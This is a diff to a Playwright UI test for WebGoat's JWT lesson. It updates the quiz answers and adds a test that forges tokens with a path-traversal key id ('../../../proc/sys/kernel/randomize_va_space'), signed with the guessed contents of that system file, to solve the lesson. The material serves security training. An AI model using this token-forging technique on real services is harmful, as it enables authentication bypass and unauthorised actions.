@@ -42,6 +42,7 @@ import org.owasp.webgoat.playwright.webgoat.PlaywrightTest;
 import org.owasp.webgoat.playwright.webgoat.demo.Demo;
 import org.owasp.webgoat.playwright.webgoat.helpers.Authentication;
 import org.owasp.webgoat.playwright.webgoat.pages.lessons.AssignmentPage;
+import org.owasp.webgoat.playwright.webgoat.helpers.Navigation;
 
 class JWTLessonUITest extends PlaywrightTest {
 
@@ -139,11 +140,11 @@ class JWTLessonUITest extends PlaywrightTest {
   @DisplayName("the quiz marks wrong and correct answers")
   void solveQuiz() {
     lesson.goToPage(8);
-    lesson.answerQuiz(2, 2);
+    lesson.answerQuiz(1, 1);
     assertThat(lesson.quizQuestions("incorrect")).hasCount(1);
     lesson.assertNotSolved(8);
 
-    lesson.answerQuiz(1, 2);
+    lesson.answerQuiz(0, 1);
     assertThat(lesson.quizQuestions("correct")).hasCount(2);
     lesson.assertSolved(8);
   }
@@ -209,7 +210,7 @@ class JWTLessonUITest extends PlaywrightTest {
     var keys = generator.generateKeyPair();
     var keySet = new JsonWebKeySet(new RsaJsonWebKey((RSAPublicKey) keys.getPublic())).toJson();
     var webWolf = lesson.getPage().context().newPage();
-    webWolf.navigate(webWolfURL("files"));
+    Navigation.navigate(webWolf, webWolfURL("files"));
     webWolf
         .locator("input[type=file]")
         .setInputFiles(
@@ -254,6 +255,40 @@ class JWTLessonUITest extends PlaywrightTest {
         token("Tom").setHeader(header).signWith(SignatureAlgorithm.HS256, key).compact());
 
     lesson.assertSolved(18);
+  }
+
+  @Test
+  @DisplayName("a key id with ../ signs the token with the content of another file")
+  void traverseKeyId() {
+    lesson.goToPage(19);
+    lesson.button("Delete").last().click();
+    assertThat(lesson.feedback()).isVisible();
+    lesson.assertNotSolved(19);
+
+    var unknownKey =
+        new HashMap<String, Object>(
+            Map.of(Header.TYPE, Header.JWT_TYPE, JwsHeader.KEY_ID, "unknown"));
+    deleteTom(
+        "kid-path",
+        token("Tom").setHeader(unknownKey).signWith(SignatureAlgorithm.HS256, "x".getBytes(StandardCharsets.UTF_8))
+            .compact());
+    assertThat(lesson.output()).containsText("/opt/webgoat/keys/unknown");
+
+    var header =
+        new HashMap<String, Object>(
+            Map.of(
+                Header.TYPE,
+                Header.JWT_TYPE,
+                JwsHeader.KEY_ID,
+                "../../../proc/sys/kernel/randomize_va_space"));
+    deleteTom(
+        "kid-path",
+        token("Tom")
+            .setHeader(header)
+            .signWith(SignatureAlgorithm.HS256, "2".getBytes(StandardCharsets.UTF_8))
+            .compact());
+
+    lesson.assertSolved(19);
   }
 
   private Locator votingItems() {
